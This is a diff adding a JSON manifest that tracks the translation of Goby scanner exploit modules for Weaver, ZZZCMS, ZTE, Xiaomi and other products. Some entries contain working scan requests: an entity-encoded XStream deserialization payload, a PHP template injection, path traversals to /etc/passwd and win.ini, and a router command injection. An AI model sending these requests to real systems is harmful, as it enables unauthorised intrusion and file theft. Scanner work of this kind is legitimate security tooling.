1;&#x63;&#x68;&#x65;&#x2e;&#x62;&#x63;&#x65;&#x6c;&#x2e;&#x69;&#x6e;&#x74;&#x65;&#x72;&#x6e;&#x61;&#x6c;&#x2e;&#x75;&#x74;&#x69;&#x6c;&#x2e;&#x43;&#x6c;&#x61;&#x73;&#x73;&#x4c;&#x6f;&#x61;&#x64;&#x65;&#x72;&#x27;&#x20;&#x72;&#x65;&#x66;&#x65;&#x72;&#x65;&#x6e;&#x63;&#x65;&#x3d;&#x27;&#x2e;&#x2e;&#x27;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x64;&#x65;&#x66;&#x61;&#x75;&#x6c;&#x74;&#x41;&#x73;&#x73;&#x65;&#x72;&#x74;&#x69;&#x6f;&#x6e;&#x53;&#x74;&#x61;&#x74;&#x75;&#x73;&#x3e;&#x66;&#x61;&#x6c;&#x73;&#x65;&#x3c;&#x2f;&#x64;&#x65;&#x66;&#x61;&#x75;&#x6c;&#x74;&#x41;&#x73;&#x73;&#x65;&#x72;&#x74;&#x69;&#x6f;&#x6e;&#x53;&#x74;&#x61;&#x74;&#x75;&#x73;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x63;&#x6c;&#x61;&#x73;&#x73;&#x65;&#x73;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x69;&#x67;&#x6e;&#x6f;&#x72;&#x65;&#x64;&#x5f;&#x5f;&#x70;&#x61;&#x63;&#x6b;&#x61;&#x67;&#x65;&#x73;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x73;&#x74;&#x72;&#x69;&#x6e;&#x67;&#x3e;&#x6a;&#x61;&#x76;&#x61;&#x2e;&#x3c;&#x2f;&#x73;&#x74;&#x72;&#x69;&#x6e;&#x67;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x73;&#x74;&#x72;&#x69;&#x6e;&#x67;&#x3e;&#x6a;&#x61;&#x76;&#x61;&#x78;&#x2e;&#x3c;&#x2f;&#x73;&#x74;&#x72;&#x69;&#x6e;&#x67;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x73;&#x74;&#x72;&#x69;&#x6e;&#x67;&#x3e;&#x73;&#x75;&#x6e;&#x2e;&#x3c;&#x2f;&#x73;&#x74;&#x72;&#x69;&#x6e;&#x67;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x69;&#x67;&#x6e;&#x6f;&#x72;&#x65;&#x64;&#x5f;&#x5f;&#x70;&#x61;&#x63;&#x6b;&#x61;&#x67;&#x65;&#x73;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x72;&#x65;&#x70;&#x6f;&#x73;&#x69;&#x74;&#x6f;&#x72;&#x79;&#x20;&#x63;&#x6c;&#x61;&#x73;&#x73;&#x3d;&#x27;&#x63;&#x6f;&#x6d;&#x2e;&#x73;&#x75;&#x6e;&#x2e;&#x6f;&#x72;&#x67;&#x2e;&#x61;&#x70;&#x61;&#x63;&#x68;&#x65;&#x2e;&#x62;&#x63;&#x65;&#x6c;&#x2e;&#x69;&#x6e;&#x74;&#x65;&#x72;&#x6e;&#x61;&#x6c;&#x2e;&#x75;&#x74;&#x69;&#x6c;&#x2e;&#x53;&#x79;&#x6e;&#x74;&#x68;&#x65;&#x74;&#x69;&#x63;&#x52;&#x65;&#x70;&#x6f;&#x73;&#x69;&#x74;&#x6f;&#x72;&#x79;&#x27;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x5f;&#x5f;&#x70;&#x61;&#x74;&#x68;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x70;&#x61;&#x74;&#x68;&#x73;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x63;&#x6c;&#x61;&#x73;&#x73;&#x5f;&#x5f;&#x70;&#x61;&#x74;&#x68;&#x3e;&#x2e;&#x3c;&#x2f;&#x63;&#x6c;&#x61;&#x73;&#x73;&#x5f;&#x5f;&#x70;&#x61;&#x74;&#x68;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x5f;&#x5f;&#x70;&#x61;&#x74;&#x68;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x5f;&#x5f;&#x6c;&#x6f;&#x61;&#x64;&#x65;&#x64;&#x43;&#x6c;&#x61;&#x73;&#x73;&#x65;&#x73;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x72;&#x65;&#x70;&#x6f;&#x73;&#x69;&#x74;&#x6f;&#x72;&#x79;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x64;&#x65;&#x66;&#x65;&#x72;&#x54;&#x6f;&#x20;&#x63;&#x6c;&#x61;&#x73;&#x73;&#x3d;&#x27;&#x73;&#x75;&#x6e;&#x2e;&#x6d;&#x69;&#x73;&#x63;&#x2e;&#x4c;&#x61;&#x75;&#x6e;&#x63;&#x68;&#x65;&#x72;&#x24;&#x45;&#x78;&#x74;&#x43;&#x6c;&#x61;&#x73;&#x73;&#x4c;&#x6f;&#x61;&#x64;&#x65;&#x72;&#x27;&#x20;&#x72;&#x65;&#x66;&#x65;&#x72;&#x65;&#x6e;&#x63;&#x65;&#x3d;&#x27;&#x2e;&#x2e;&#x2f;&#x70;&#x61;&#x72;&#x65;&#x6e;&#x74;&#x27;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x70;&#x72;&#x6f;&#x63;&#x65;&#x73;&#x73;&#x6f;&#x72;&#x43;&#x4c;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x69;&#x74;&#x65;&#x72;&#x61;&#x74;&#x6f;&#x72;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x74;&#x79;&#x70;&#x65;&#x3e;&#x4b;&#x45;&#x59;&#x53;&#x3c;&#x2f;&#x74;&#x79;&#x70;&#x65;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x65;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x69;&#x6e;&#x20;&#x63;&#x6c;&#x61;&#x73;&#x73;&#x3d;&#x27;&#x6a;&#x61;&#x76;&#x61;&#x2e;&#x69;&#x6f;&#x2e;&#x42;&#x79;&#x74;&#x65;&#x41;&#x72;&#x72;&#x61;&#x79;&#x49;&#x6e;&#x70;&#x75;&#x74;&#x53;&#x74;&#x72;&#x65;&#x61;&#x6d;&#x27;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x62;&#x75;&#x66;&#x3e;&#x3c;&#x2f;&#x62;&#x75;&#x66;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x70;&#x6f;&#x73;&#x3e;&#x30;&#x3c;&#x2f;&#x70;&#x6f;&#x73;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x6d;&#x61;&#x72;&#x6b;&#x3e;&#x30;&#x3c;&#x2f;&#x6d;&#x61;&#x72;&#x6b;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x63;&#x6f;&#x75;&#x6e;&#x74;&#x3e;&#x30;&#x3c;&#x2f;&#x63;&#x6f;&#x75;&#x6e;&#x74;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x69;&#x6e;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x69;&#x73;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x63;&#x6f;&#x6e;&#x73;&#x75;&#x6d;&#x65;&#x64;&#x3e;&#x66;&#x61;&#x6c;&#x73;&#x65;&#x3c;&#x2f;&#x63;&#x6f;&#x6e;&#x73;&#x75;&#x6d;&#x65;&#x64;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x64;&#x61;&#x74;&#x61;&#x53;&#x6f;&#x75;&#x72;&#x63;&#x65;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x74;&#x72;&#x61;&#x6e;&#x73;&#x66;&#x65;&#x72;&#x46;&#x6c;&#x61;&#x76;&#x6f;&#x72;&#x73;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x64;&#x61;&#x74;&#x61;&#x48;&#x61;&#x6e;&#x64;&#x6c;&#x65;&#x72;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x64;&#x61;&#x74;&#x61;&#x4c;&#x65;&#x6e;&#x3e;&#x30;&#x3c;&#x2f;&#x64;&#x61;&#x74;&#x61;&#x4c;&#x65;&#x6e;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x2f;&#x63;&#x6f;&#x6d;&#x2e;&#x73;&#x75;&#x6e;&#x2e;&#x78;&#x6d;&#x6c;&#x2e;&#x69;&#x6e;&#x74;&#x65;&#x72;&#x6e;&#x61;&#x6c;&#x2e;&#x62;&#x69;&#x6e;&#x64;&#x2e;&#x76;&#x32;&#x2e;&#x72;&#x75;&#x6e;&#x74;&#x69;&#x6d;&#x65;&#x2e;&#x75;&#x6e;&#x6d;&#x61;&#x72;&#x73;&#x68;&#x61;&#x6c;&#x6c;&#x65;&#x72;&#x2e;&#x42;&#x61;&#x73;&#x65;&#x36;&#x34;&#x44;&#x61;&#x74;&#x61;&#x3e;&#x0a;&#x20;&#x20;&#x20;&#x20;&#x3c;&#x63;&#x6f;&#x6d;&#x2e;&#x73;&#x75;&#x6e;&#x2e;&#x78;&#x6d;&#x6c;&#x2e;&#x69;&#x6e;&#x74;&#x65;&#x72;&#x6e;&#x61;&#x6c;&#x2e;&#x62;&#x69;&#x6e;&#x64;&#x2e;&#x76;&#x32;&#x2e;&#x72;&#x75;&#x6e;&#x74;&#x69;&#x6d;&#x65;&#x2e;&#x75;&#x6e;&#x6d;&#x61;&#x72;&#x73;&#x68;&#x61;&#x6c;&#x6c;&#x65;&#x72;&#x2e;&#x42;&#x61;&#x73;&#x65;&#x36;&#x34;&#x44;&#x61;&#x74;&#x61;&#x20;&#x72;&#x65;&#x66;&#x65;&#x72;&#x65;&#x6e;&#x63;&#x65;&#x3d;&#x27;&#x2e;&#x2e;&#x2f;&#x63;&#x6f;&#x6d;&#x2e;&#x73;&#x75;&#x6e;&#x2e;&#x78;&#x6d;&#x6c;&#x2e;&#x69;&#x6e;&#x74;&#x65;&#x72;&#x6e;&#x61;&#x6c;&#x2e;&#x62;&#x69;&#x6e;&#x64;&#x2e;&#x76;&#x32;&#x2e;&#x72;&#x75;&#x6e;&#x74;&#x69;&#x6d;&#x65;&#x2e;&#x75;&#x6e;&#x6d;&#x61;&#x72;&#x73;&#x68;&#x61;&#x6c;&#x6c;&#x65;&#x72;&#x2e;&#x42;&#x61;&#x73;&#x65;&#x36;&#x34;&#x44;&#x61;&#x74;&#x61;&#x27;&#x2f;&#x3e;&#x0a;&#x20;&#x20;&#x3c;&#x2f;&#x6a;&#x61;&#x76;&#x61;&#x2e;&#x75;&#x74;&#x69;&#x6c;&#x2e;&#x50;&#x72;&#x69;&#x6f;&#x72;&#x69;&#x74;&#x79;&#x51;&#x75;&#x65;&#x75;&#x65;&#x3e;&#x0a;&#x3c;&#x2f;&#x6a;&#x61;&#x76;&#x61;&#x2e;&#x75;&#x74;&#x69;&#x6c;&#x2e;&#x50;&#x72;&#x69;&#x6f;&#x72;&#x69;&#x74;&#x79;&#x51;&#x75;&#x65;&#x75;&#x65;&#x3e;/web:string><web:string>2</web:string></web:doCreateWorkflowRequest></soapenv:Body></soapenv:Envelope>",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "500"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "VulTest"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "973": {
+    "source": "goby/golib/exploits/user/Weaver_e_cology_OA_XStream_RCE_CVE_2021_21350.go",
+    "sha256": "c424e8a371f80f5735960f9eeb0a067c0d1755862991156e381debb1465733b7",
+    "name": "Weaver e_cology OA XStream Remote Code Execution",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "981": {
+    "source": "goby/golib/exploits/user/Webgrind_File_read_cve_2018_12909.go",
+    "sha256": "5398e319602f2ebe2cea9a6f3c795c4a3b3c428f1af60566c263f83f8bdae007",
+    "name": "Webgrind_File_read_cve-2018-12909",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1021": {
+    "source": "goby/golib/exploits/user/ZZZCMS_parserSearch_RCE.go",
+    "sha256": "37f6006e14d7872d73db20cf0a29b5952c1e8010764617ad7decac822cce7d4a",
+    "name": "ZZZCMS parserSearch RCE",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: Cmd"
+    ],
+    "scan_callback_sha256": "aaee81a0cc457ee10c3754aa9ab7d7141ad0e24864d6e94f172b6f6a04c97a4c",
+    "exploit_callback_sha256": "79eb9000219761577017e093f442427701e0de4a52c5969a2610f55a20688dfd",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/?location=search",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "keys={if:=PHPINFO()}{end if}",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "500"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "phpinfo()"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "1024": {
+    "source": "goby/golib/exploits/user/ZhongQing_naibo_Education_Cloud_Platform_Information_leakage.go",
+    "sha256": "6cf14f3879e045b5b86e7dc36247ed3dd23ebb17648c14dea18e8f62faf8045c",
+    "name": "ZhongQing naibo Education Cloud Platform Information leakage",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1025": {
+    "source": "goby/golib/exploits/user/ZhongQing_naibo_Education_Cloud_platform_reset_password.go",
+    "sha256": "29e744d53e7459f8fb5146b228091338e8784fd29137e06805bf4b5357a82b89",
+    "name": "ZhongQing naibo Education Cloud platform reset password",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1029": {
+    "source": "goby/golib/exploits/user/ZhongYuan_iAudit_get_luser_by_sshport.php_RCE.go",
+    "sha256": "2553da0def7c5bc4f6a5918012d8eca1cd9516af658e0daab830689b1af52d32",
+    "name": "ZhongYuan iAudit get_luser_by_sshport.php RCE",
+    "phases": {
+      "scan": "native_scan_callback_not_translated",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [
+      "randomized file upload/write plus derived follow-up request and cleanup; original request count/response extraction not represented by fixed callback adapter"
+    ],
+    "exploit_problems": [
+      "dynamic exploit parameters: Cmd",
+      "randomized file/identifier generation and state-changing follow-up requests"
+    ],
+    "scan_callback_sha256": "8e167b5f36363ef2970202dea95b9dc19411939f4a090eddedeb284795bc1063",
+    "exploit_callback_sha256": "408f000becdb2e3b008226381fcc045e153c851843c55d975963f122cac2e53a",
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1030": {
+    "source": "goby/golib/exploits/user/ZhongkeWangwei_Next_generation_firewall_File_read.go",
+    "sha256": "5295d4d4b05fd84b471f6b9ea340800b823651b8c8c1341276932e1f2ce2873b",
+    "name": "ZhongkeWangwei Next generation firewall File read",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File"
+    ],
+    "scan_callback_sha256": "0c9eb83a2660f47e56f4a9156cb46993bba49f210ddac132715d496ccd6bd3ad",
+    "exploit_callback_sha256": "bf15b284135dcce1e773f1986f53e9992f383499ab85b4032147a0f731d4430b",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/download.php?&class=vpn&toolname=../../../../../../../../etc/passwd",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "1031": {
+    "source": "goby/golib/exploits/user/Zhongxing_F460_web_shell_cmd.gch_RCE.go",
+    "sha256": "ae599f7c7027d47bd12b67d35a5605bed8b9b91bb7a5e3024fce629fc7f3e0eb",
+    "name": "Zhongxing F460 web_shell_cmd.gch RCE",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "source_callback_noop_returns_input_result"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "original exploit callback returns input ExploitResult without success or a request; no successful exploit behavior exists to port"
+    ],
+    "scan_callback_sha256": "0d4a471564d3715254afdb1b4a20c8688fe438cffc259da109270920dd103de2",
+    "exploit_callback_sha256": "fa3d7d587f9098ca2ccfd7b150075d64daecfdd153ccc200e4d50befef8e4edd",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/web_shell_cmd.gch",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "IF_ACTION=apply&IF_ERRORSTR=SUCC&IF_ERRORPARAM=SUCC&IF_ERRORTYPE=-1&Cmd=ls&CmdAck=",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "539": {
+    "source": "goby/golib/exploits/user/dahua_DSS_Arbitrary_file_download_cnvd_2020_61986.go",
+    "sha256": "88543abc7061bd0615ff2bff910da93212dfdb3a1918c0078d3b7cfe539b007d",
+    "name": "Dahua DSS System Arbitrary file download CNVD-2020-61986",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1058": {
+    "source": "goby/golib/exploits/user/landray_oa_treexml_rce.go",
+    "sha256": "66faf1884b2dfc6dca5e4a9417761f02ffce6be330841c0580755075b52a4d06",
+    "name": "蓝凌OA treexml.tmpl 远程代码执行漏洞",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1062": {
+    "source": "goby/golib/exploits/user/nsoft_EWEBS_casmain.xgi_File_read.go",
+    "sha256": "62fb7b204762a15f8e31d4f281b5b7c2564e0543301e68ea38e4184a57db58d6",
+    "name": "nsoft-EWEBS casmain.xgi File read",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File"
+    ],
+    "scan_callback_sha256": "8dcb180b831a5216b98b0ff8cf184818d026ddbdc22681d88b1b2aaf1b558f20",
+    "exploit_callback_sha256": "8af98b6efdfdae67c4a3e66a1e04b3f51c5cd8b82762d2902bfbea2d32af4b1b",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/casmain.xgi",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "Language_S=../../../../../../../windows/win.ini",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "for 16-bit app support"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "1070": {
+    "source": "goby/golib/exploits/user/showDocGo.go",
+    "sha256": "7bce665e8dba5465b0a8bfe89184078ea73a6d7d1c9ac68ce2b006f6271b2991",
+    "name": "showDocGo",
+    "phases": {
+      "scan": "native_scan_callback_not_translated",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [
+      "randomized file upload/write plus derived follow-up request and cleanup; original request count/response extraction not represented by fixed callback adapter",
+      "response regex extraction selects generated upload path; source slice/index semantics require explicit staged adapter"
+    ],
+    "exploit_problems": [
+      "dynamic exploit parameters: AttackType, cmd",
+      "requires original godclient reverse-shell/session/key infrastructure",
+      "regex response extraction with Go capture/index/replacement behavior",
+      "runtime binary/base64 payload construction",
+      "runtime parameterized request construction/output formatting",
+      "randomized file/identifier generation and state-changing follow-up requests"
+    ],
+    "scan_callback_sha256": "210aa2d838cd238132f01ad50b4de3dd106e4f50314c7bbc047d00d5efa1f1be",
+    "exploit_callback_sha256": "145996428c068578026c12c62497e9786fb673b76dbdb2dc3d38101fdeb037e9",
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1071": {
+    "source": "goby/golib/exploits/user/showDocJson.go",
+    "sha256": "4e63488f6b6323eb21de7366a71049df77352501b3aba91f8c2d07c1647e362a",
+    "name": "Showdoc存在文件上传漏洞",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "1081": {
+    "source": "goby/golib/exploits/user/xiaomi_Mi_wiFi_From_File_Read_To_Login_CVE_2019_18370.go",
+    "sha256": "f7eaabe4d63d8aa2c0a73e42f4e9af2bc266b85a4b18d4d2c33e5750d41baaf1",
+    "name": "xiaomi Mi wiFi From File Read To Login (CVE-2019-18370)",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  }
+}
